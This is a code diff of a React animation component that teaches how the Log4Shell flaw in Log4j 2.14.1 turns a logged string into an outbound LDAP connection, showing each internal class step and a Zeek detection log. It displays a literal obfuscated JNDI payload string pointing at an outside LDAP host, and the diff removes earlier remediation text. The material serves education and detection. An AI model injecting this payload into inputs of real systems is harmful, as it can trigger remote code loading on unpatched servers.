@@ -5,141 +5,155 @@ import gsap from 'gsap';
 import { AnimeClipStage, type ClipTimelineApi } from '../../AnimeClipStage';
 import { FilmBackdrop } from '../../FilmBackdrop';
 import { clipPace } from '../../clipPace';
+import { INK, T } from './parts';
 
-const FONT = 'ui-monospace, monospace';
+/** A line of text goes down four stairs of code and leaves the last one as a network connection. */
 
 const BEATS = [
   {
     id: 0,
     tag: '01',
-    title: 'Billing microservice logs incoming header through log4j-core-2.14.1.jar',
-    story: 'The parcel enters the copper mailroom printing press for routine ledger stamping.',
-    technical: 'APP-JVM-01 (PID 4418) passes untrusted X-Api-Version string into logger.info().',
+    title: 'The message is searched for an expression',
+    story: 'The text should only be written down. The writer reads it first and finds a special sign.',
+    technical: 'MessagePatternConverter.format() finds "${" in the message and passes the text on.',
   },
   {
     id: 1,
     tag: '02',
-    title: 'MessagePatternConverter evaluates lookup tokens when formatMsgNoLookups=false',
-    story: 'Spinning press gears mistakenly interpret envelope ink as an active remote pickup order.',
-    technical: 'Log4j2 2.0-beta9 – 2.14.1 recursively resolves lookup syntax inside untrusted log strings.',
+    title: 'The inner expression is worked out first',
+    story: 'The roundabout part becomes one plain letter, and the disguise is gone.',
+    technical: 'StrSubstitutor.replace() turns ${lower:j} into j.',
   },
   {
     id: 2,
     tag: '03',
-    title: 'JndiLookup invokes javax.naming.InitialContext.lookup() against remote directory',
-    story: 'Passive ink crosses the boundary into an active network request straight out of the mailroom.',
-    technical: 'JndiManager initiates external directory lookup (LDAP/RMI) controlled by untrusted input.',
+    title: 'The word before the colon selects a helper',
+    story: 'A list says which helper is responsible for this word. The list has an entry for it.',
+    technical: 'Interpolator looks up the key jndi in strLookupMap and gets the object JndiLookup.',
   },
   {
     id: 3,
     tag: '04',
-    title: 'SBOM & runtime JAR inventory hunting uncovers hidden shaded log4j-core copies',
-    story: 'Engineers inspect every nested side press in the building so legacy gear sets cannot hide.',
-    technical: 'Scan containers, fat JARs, WAR archives, and running JVM classpaths for log4j-core < 2.17.1.',
+    title: 'The helper opens a connection before the line is written',
+    story: 'The helper calls the address in the text. The line in the log is still not written.',
+    technical: 'JndiLookup.lookup() → JndiManager.lookup() → LDAP to 198.51.100.42, port 1389. Zeek writes the search to ldap_search.log.',
   },
 ];
 
 const CAMERAS = [
-  { id: 'WIDE', transform: 'scale(1)' },
-  { id: 'PARSER', transform: 'scale(1.24) translate(105px, -20px)' },
-  { id: 'JNDI', transform: 'scale(1.26) translate(-10px, -20px)' },
-  { id: 'SBOM', transform: 'scale(1.24) translate(-40px, -110px)' },
+  { id: 'ALL STAIRS', transform: 'scale(1)' },
+  { id: 'EXPRESSION', transform: 'scale(1.45) translate(15%, 14%)' },
+  { id: 'TABLE', transform: 'scale(1.45) translate(-4%, -4%)' },
+  { id: 'NETWORK', transform: 'scale(1.45) translate(-15%, -12%)' },
 ];
 
+const STAIRS = [
+  { x: 40, y: 140, name: 'MessagePatternConverter', job: 'finds the sign ${' },
+  { x: 280, y: 236, name: 'StrSubstitutor', job: 'solves inner parts' },
+  { x: 520, y: 332, name: 'Interpolator', job: 'selects a helper' },
+  { x: 760, y: 428, name: 'JndiLookup', job: 'asks a directory' },
+] as const;
+
+const KEYS = ['date', 'env', 'lower', 'jndi'] as const;
+
 export function Log4jStep2LookupClip() {
-  const build = useCallback(({ root, setBeat }: ClipTimelineApi) => {
-    const q = (sel: string) => root.querySelectorAll(sel);
-    const tl = gsap.timeline();
-    tl.set(q('.l2-w1, .l2-w2'), { strokeDasharray: 280, strokeDashoffset: 280 });
-    tl.set(q('.l2-jndi, .l2-sbom, .l2-def'), { autoAlpha: 0, y: 12 });
+  const build = useCallback(({ q, setBeat }: ClipTimelineApi) => {
+    const tl = gsap.timeline({ defaults: { ease: 'power2.inOut' } });
+    const step = (i: number) => q(`.stair-${i} .edge`);
 
-    tl.addLabel('b0').call(() => setBeat(0), [], 'b0');
-    tl.to(q('.l2-w1'), { strokeDashoffset: 0, duration: clipPace.travel, ease: 'none' }, 'b0');
+    gsap.set(q('.raw'), { x: 40, y: 0, autoAlpha: 1 });
+    gsap.set(q('.solved, .prefix, .address, .zeek, .wire, .server-lit, .mark, .scan'), { autoAlpha: 0 });
+    gsap.set(q('.solved'), { x: 280, y: 0 });
+    gsap.set(q('.prefix'), { x: 520, y: 0 });
+    gsap.set(q('.address'), { x: 590, y: 0 });
+    gsap.set(q('.edge'), { attr: { stroke: INK.line } });
+    gsap.set(q('.wire'), { attr: { x2: 992 } });
+    gsap.set(q('.key-jndi'), { attr: { fill: INK.text } });
+
+    tl.addLabel('beat0', 0).call(() => setBeat(0), [], 'beat0');
+    tl.to(step(0), { attr: { stroke: INK.amber }, duration: 0.5 }, 'beat0+=0.4');
+    tl.to(q('.mark'), { autoAlpha: 1, duration: clipPace.teach }, 'beat0+=0.9');
     tl.to({}, { duration: clipPace.hold });
 
-    tl.addLabel('b1').call(() => setBeat(1), [], 'b1');
-    tl.to(q('.l2-jndi'), { autoAlpha: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'b1');
+    tl.addLabel('beat1').call(() => setBeat(1), [], 'beat1');
+    tl.set(q('.mark'), { autoAlpha: 0 }, 'beat1');
+    tl.to(q('.raw'), { x: 280, y: 96, duration: clipPace.travel }, 'beat1');
+    tl.to(step(1), { attr: { stroke: INK.amber }, duration: 0.4 }, 'beat1+=0.9');
+    tl.to(q('.raw .inner'), { attr: { fill: INK.amber }, duration: 0.4 }, 'beat1+=1.3');
+    tl.to(q('.raw'), { autoAlpha: 0, duration: 0.5 }, 'beat1+=2.4');
+    tl.to(q('.solved'), { autoAlpha: 1, duration: 0.5 }, 'beat1+=2.9');
+    tl.to({}, { duration: clipPace.hold + 0.4 });
+
+    tl.addLabel('beat2').call(() => setBeat(2), [], 'beat2');
+    tl.to(q('.solved'), { x: 520, y: 96, duration: clipPace.travel }, 'beat2');
+    tl.to(step(2), { attr: { stroke: INK.amber }, duration: 0.4 }, 'beat2+=0.9');
+    tl.set(q('.solved'), { autoAlpha: 0 }, 'beat2+=1.4');
+    tl.set(q('.prefix, .address'), { autoAlpha: 1 }, 'beat2+=1.4');
+    tl.set(q('.scan'), { autoAlpha: 1, y: 0 }, 'beat2+=1.6');
+    KEYS.slice(1).forEach((_, i) => tl.to(q('.scan'), { y: (i + 1) * 26, duration: 0.55 }, `beat2+=${1.9 + i * 0.75}`));
+    tl.to(q('.key-jndi'), { attr: { fill: INK.red }, duration: 0.3 }, 'beat2+=4');
     tl.to({}, { duration: clipPace.hold });
 
-    tl.addLabel('b2').call(() => setBeat(2), [], 'b2');
-    tl.to(q('.l2-w2'), { strokeDashoffset: 0, duration: 0.7, ease: 'none' }, 'b2');
-    tl.to(q('.l2-sbom'), { autoAlpha: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'b2+=0.35');
-    tl.to({}, { duration: clipPace.hold });
-
-    tl.addLabel('b3').call(() => setBeat(3), [], 'b3');
-    tl.to(q('.l2-def'), { autoAlpha: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'b3');
+    tl.addLabel('beat3').call(() => setBeat(3), [], 'beat3');
+    tl.set(q('.prefix'), { autoAlpha: 0.35 }, 'beat3');
+    tl.to(q('.address'), { x: 760, y: 96, duration: clipPace.travel }, 'beat3');
+    tl.to(step(3), { attr: { stroke: INK.red }, duration: 0.4 }, 'beat3+=1');
+    tl.set(q('.wire'), { autoAlpha: 1 }, 'beat3+=1.4');
+    tl.to(q('.wire'), { attr: { x2: 1034 }, duration: clipPace.teach, ease: 'none' }, 'beat3+=1.4');
+    tl.to(q('.server-lit'), { autoAlpha: 1, duration: 0.4 }, 'beat3+=3');
+    tl.to(q('.zeek'), { autoAlpha: 1, duration: 0.5 }, 'beat3+=3.4');
     tl.to({}, { duration: clipPace.end });
     return tl;
   }, []);
 
   return (
-    <AnimeClipStage
-      testId="technical-clip-log4j-step2"
-      stageLabel="STEP #2"
-      mitreId="T1190"
-      beats={BEATS}
-      cameras={CAMERAS}
-      build={build}
-    >
-      <svg viewBox="0 0 1200 640" className="block h-full w-full" role="img" aria-label="Log4j2 MessagePatternConverter JndiLookup flaw">
-        <FilmBackdrop prefix="l2" />
-        <text x="28" y="30" fill="#94a3b8" fontSize="12" fontFamily={FONT} letterSpacing="0.12em">
-          JVM RUNTIME ANALYSIS · LOG4J2 MESSAGEPATTERNCONVERTER JNDILOOKUP FLAW
-        </text>
-        <text x="1172" y="30" textAnchor="end" fill="#64748b" fontSize="12" fontFamily={FONT}>
-          APP-JVM-01 · PID 4418
-        </text>
+    <AnimeClipStage testId="technical-clip-log4j-step2" stageLabel="STEP #2" mitreId="T1190" beats={BEATS} cameras={CAMERAS} build={build}>
+      <svg viewBox="0 0 1200 640" className="block h-full w-full" role="img" aria-label="The logged text passes four code stages of Log4j 2.14.1 and becomes an LDAP connection">
+        <FilmBackdrop prefix="l4s2" />
+        <T x={1160} y={40} textAnchor="end" fill={INK.sky} fontWeight={700}>java PID 4418</T>
+        <T x={1160} y={64} textAnchor="end" fill={INK.dim}>log4j-core 2.14.1</T>
+        <T x={40} y={56} fill={INK.dim}>message to be logged</T>
 
-        <rect x="40" y="138" width="300" height="314" rx="14" fill="#1e293b" stroke="#f59e0b" strokeWidth="2.4" />
-        <text x="190" y="172" textAnchor="middle" fill="#fde68a" fontSize="13" fontWeight="700" fontFamily={FONT}>APPLICATION LOGGER</text>
-        <text x="190" y="198" textAnchor="middle" fill="#f8fafc" fontSize="12" fontWeight="700" fontFamily={FONT}>log4j-core-2.14.1.jar</text>
-        <rect x="62" y="222" width="256" height="98" rx="10" fill="#451a03" stroke="#f59e0b" strokeWidth="1.8" />
-        <text x="190" y="250" textAnchor="middle" fill="#fef08a" fontSize="11.5" fontWeight="700" fontFamily={FONT}>logger.info(header)</text>
-        <text x="190" y="278" textAnchor="middle" fill="#fcd34d" fontSize="10.5" fontFamily={FONT}>formatMsgNoLookups = false</text>
-        <text x="190" y="300" textAnchor="middle" fill="#fde68a" fontSize="10.5" fontFamily={FONT}>Default in 2.0-beta9 – 2.14.1</text>
-        <rect x="62" y="336" width="256" height="92" rx="10" fill="#0f172a" stroke="#64748b" strokeWidth="1.6" />
-        <text x="190" y="366" textAnchor="middle" fill="#cbd5e1" fontSize="11.5" fontWeight="700" fontFamily={FONT}>Boundary Violation</text>
-        <text x="190" y="394" textAnchor="middle" fill="#94a3b8" fontSize="10.5" fontFamily={FONT}>Passive log text triggers</text>
-        <text x="190" y="414" textAnchor="middle" fill="#94a3b8" fontSize="10.5" fontFamily={FONT}>active directory lookups</text>
+        {STAIRS.map((s, i) => (
+          <g key={s.name} className={`stair-${i}`}>
+            <rect className="edge" x={s.x} y={s.y} width={226} height={i === 2 ? 212 : 76} rx={10} fill={INK.panel} stroke={INK.line} strokeWidth={2.6} />
+            <T x={s.x + 12} y={s.y + 30} size={s.name.length > 20 ? 14.6 : 15.5} fontWeight={700}>{s.name}</T>
+            <T x={s.x + 12} y={s.y + 56} size={15.5} fill={INK.dim}>{s.job}</T>
+          </g>
+        ))}
 
-        <line className="l2-w1" x1="344" y1="295" x2="416" y2="295" stroke="#ef4444" strokeWidth="4" />
+        <g className="scan"><rect x={526} y={404} width={214} height={26} rx={5} fill="#78350f" fillOpacity={0.75} stroke={INK.amber} strokeWidth={1.6} /></g>
+        {KEYS.map((k, i) => (
+          <T key={k} x={536} y={423 + i * 26} size={15.5} className={`key-${k}`}>{`${k.padEnd(6)}${{ date: 'DateLookup', env: 'Environment…', lower: 'LowerLookup', jndi: 'JndiLookup' }[k]}`}</T>
+        ))}
+        <T x={536} y={531} size={15.5} fill={INK.dim}>strLookupMap</T>
 
-        <g className="l2-jndi">
-          <rect x="420" y="138" width="340" height="314" rx="16" fill="#0f172a" stroke="#ef4444" strokeWidth="2.4" />
-          <text x="590" y="172" textAnchor="middle" fill="#fca5a5" fontSize="13" fontWeight="700" fontFamily={FONT}>JNDILOOKUP ENGINE</text>
-          <text x="590" y="196" textAnchor="middle" fill="#e2e8f0" fontSize="11.5" fontFamily={FONT}>MessagePatternConverter</text>
-          <rect x="442" y="218" width="296" height="106" rx="10" fill="#450a0a" stroke="#f43f5e" strokeWidth="2" />
-          <text x="590" y="246" textAnchor="middle" fill="#fecaca" fontSize="11.5" fontWeight="700" fontFamily={FONT}>InitialContext.lookup()</text>
-          <text x="590" y="274" textAnchor="middle" fill="#fde68a" fontSize="10.5" fontFamily={FONT}>Parses directory URI in message</text>
-          <text x="590" y="298" textAnchor="middle" fill="#fca5a5" fontSize="10.5" fontFamily={FONT}>Attempts external LDAP/RMI fetch</text>
-          <rect x="442" y="340" width="296" height="88" rx="10" fill="#1e293b" stroke="#f59e0b" strokeWidth="1.6" />
-          <text x="590" y="368" textAnchor="middle" fill="#fde68a" fontSize="11.5" fontWeight="700" fontFamily={FONT}>Data Becomes Behavior</text>
-          <text x="590" y="394" textAnchor="middle" fill="#cbd5e1" fontSize="10.5" fontFamily={FONT}>Unintended outbound RPC call</text>
+        <g className="raw">
+          <T x={0} y={122}>{'${'}<tspan className="inner">{'${lower:j}'}</tspan>{'ndi:ldap://198.51.100.42:1389/a}'}</T>
         </g>
-
-        <line className="l2-w2" x1="764" y1="295" x2="836" y2="295" stroke="#38bdf8" strokeWidth="4" />
-
-        <g className="l2-sbom">
-          <rect x="840" y="138" width="320" height="314" rx="16" fill="#1e293b" stroke="#38bdf8" strokeWidth="2.4" />
-          <text x="1000" y="172" textAnchor="middle" fill="#7dd3fc" fontSize="13" fontWeight="700" fontFamily={FONT}>SBOM &amp; JAR HUNTING</text>
-          <text x="1000" y="198" textAnchor="middle" fill="#f8fafc" fontSize="12" fontWeight="700" fontFamily={FONT}>Locate Hidden Dependencies</text>
-          <rect x="862" y="224" width="276" height="106" rx="10" fill="#082f49" stroke="#38bdf8" strokeWidth="2" />
-          <text x="1000" y="254" textAnchor="middle" fill="#bae6fd" fontSize="11.5" fontWeight="700" fontFamily={FONT}>Nested Shaded Archives</text>
-          <text x="1000" y="282" textAnchor="middle" fill="#fde68a" fontSize="10.5" fontFamily={FONT}>Inspect WAR / EAR / Fat JARs</text>
-          <text x="1000" y="306" textAnchor="middle" fill="#cbd5e1" fontSize="10.5" fontFamily={FONT}>Flag every log4j-core &lt; 2.17.1</text>
-          <rect x="862" y="346" width="276" height="82" rx="10" fill="#052e16" stroke="#22c55e" strokeWidth="1.8" />
-          <text x="1000" y="376" textAnchor="middle" fill="#86efac" fontSize="11.5" fontWeight="700" fontFamily={FONT}>CISA ED 22-02 SCAN</text>
-          <text x="1000" y="402" textAnchor="middle" fill="#cbd5e1" fontSize="10.5" fontFamily={FONT}>Continuous TVM &amp; CI checks</text>
+        <rect className="mark" x={38} y={103} width={23} height={27} rx={4} fill="none" stroke={INK.amber} strokeWidth={2.4} />
+        <g className="solved">
+          <T x={0} y={218}>{'${'}<tspan fill={INK.red} fontWeight={700}>jndi</tspan>{':ldap://198.51.100.42:1389/a}'}</T>
         </g>
+        <g className="prefix"><T x={0} y={314} fill={INK.red} fontWeight={700}>jndi :</T></g>
+        <g className="address"><T x={0} y={314}>ldap://198.51.100.42:1389/a</T></g>
 
-        <g className="l2-def">
-          <rect x="110" y="504" width="980" height="88" rx="12" fill="#1e1b4b" stroke="#818cf8" strokeWidth="2.4" />
-          <text x="600" y="538" textAnchor="middle" fill="#e0e7ff" fontSize="14" fontWeight="700" fontFamily={FONT}>
-            INVENTORY PRIORITY: Scan running JVM classpaths and nested fat JARs — never rely on top-level pom.xml alone
-          </text>
-          <text x="600" y="566" textAnchor="middle" fill="#fde68a" fontSize="12" fontFamily={FONT}>
-            Replace every log4j-core &lt; 2.17.1 artifact to permanently eliminate MessagePatternConverter lookups
-          </text>
+        <line x1={1016} y1={436} x2={1016} y2={600} stroke={INK.dim} strokeWidth={2} strokeDasharray="6 7" />
+        <T x={1006} y={600} textAnchor="end" size={15.5} fill={INK.dim}>company</T>
+        <T x={1026} y={600} size={15.5} fill={INK.dim}>internet</T>
+        <line className="wire" x1={990} y1={466} x2={1034} y2={466} stroke={INK.red} strokeWidth={4} markerEnd="url(#l4s2-arrow-rose)" />
+        <rect x={1040} y={428} width={150} height={76} rx={10} fill="#2b0d16" stroke={INK.line} strokeWidth={2} />
+        <rect className="server-lit" x={1040} y={428} width={150} height={76} rx={10} fill="none" stroke={INK.red} strokeWidth={3} />
+        <T x={1115} y={458} textAnchor="middle" size={15.5} fontWeight={700}>198.51.100.42</T>
+        <T x={1115} y={484} textAnchor="middle" size={15.5} fill={INK.dim}>LDAP 1389</T>
+
+        <rect x={40} y={436} width={440} height={76} rx={10} fill={INK.panel} stroke={INK.line} strokeWidth={2} />
+        <T x={56} y={466} size={15.5} fill={INK.dim}>application log on disk</T>
+        <T x={56} y={494} size={15.5}>no line of this request yet ▮</T>
+        <g className="zeek">
+          <rect x={40} y={556} width={680} height={64} rx={10} fill="#07231a" stroke={INK.green} strokeWidth={2} />
+          <T x={56} y={582} size={15.5} fill={INK.green} fontWeight={700}>Zeek ldap_search.log</T>
+          <T x={56} y={606} size={15.5}>10.20.40.22 → 198.51.100.42:1389 base_object=a</T>
         </g>
       </svg>
     </AnimeClipStage>
